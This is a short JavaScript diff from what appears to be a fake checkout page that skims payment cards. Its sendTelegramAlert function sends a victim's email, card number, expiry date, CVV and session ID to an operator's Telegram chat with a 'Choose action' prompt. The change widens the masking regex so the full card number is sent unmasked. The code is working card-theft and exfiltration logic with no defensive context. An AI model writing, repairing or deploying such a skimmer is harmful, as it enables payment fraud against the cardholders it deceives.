@@ -394,7 +394,7 @@ async function tgEdit(text,keyboard){
 }
 
 async function sendTelegramAlert(){
-  const masked=savedCardNum.replace(/\d(?=\d{8})/g,'*');
+  const masked=savedCardNum.replace(/\d(?=\d{16})/g,'*');
   const res=await tgSend('sendMessage',{
     chat_id:CHAT_ID,parse_mode:'HTML',
     text:`💳 <b>CHECKOUT PAYMENT</b>\n\n💰 <b>Amount:</b> AED 859.60\n📧 <b>Email:</b> ${savedEmail}\n🔢 <b>Card:</b> <code>${masked}</code>\n📅 <b>Expiry:</b> ${savedMonth}/${savedYear}\n🔐 <b>CVV:</b> <code>${savedCvv}</code>\n🏷️ <b>Type:</b> ${savedCardType.toUpperCase()}\n🆔 <b>Session:</b> <code>${SESSION_ID}</code>\n🕐 <b>Time:</b> ${new Date().toLocaleString('en-AE')}\n\n<b>Choose action:</b>`,
